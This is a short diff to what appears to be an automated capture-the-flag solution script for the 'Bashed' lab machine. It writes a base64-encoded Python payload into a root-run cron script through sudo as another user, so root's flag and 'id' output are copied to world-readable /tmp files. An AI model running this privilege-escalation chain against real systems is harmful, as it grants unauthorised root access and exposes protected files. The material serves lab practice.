@@ -51,11 +51,11 @@ assert "ROOT_DENIED" in permission_check and "ROOT_READABLE" not in permission_c
 print("PASS: exact User Flag recovered; Root Flag is not readable before cron path", flush=True)
 
 payload = (
-    "import os\\n"
-    "with open('/tmp/bashed-root-proof','w') as f: f.write(os.popen('/usr/bin/id').read())\\n"
-    "os.chmod('/tmp/bashed-root-proof', 0o644)\\n"
-    "with open('/root/root.txt') as src, open('/tmp/bashed-root-flag-proof','w') as dst: dst.write(src.read())\\n"
-    "os.chmod('/tmp/bashed-root-flag-proof', 0o644)\\n"
+    "import os\n"
+    "with open('/tmp/bashed-root-proof','w') as f: f.write(os.popen('/usr/bin/id').read())\n"
+    "os.chmod('/tmp/bashed-root-proof', 0o644)\n"
+    "with open('/root/root.txt') as src, open('/tmp/bashed-root-flag-proof','w') as dst: dst.write(src.read())\n"
+    "os.chmod('/tmp/bashed-root-flag-proof', 0o644)\n"
 )
 encoded = base64.b64encode(payload.encode()).decode()
 cmd("echo " + encoded + " | base64 -d | sudo -u scriptmanager tee /scripts/test.py >/dev/null")
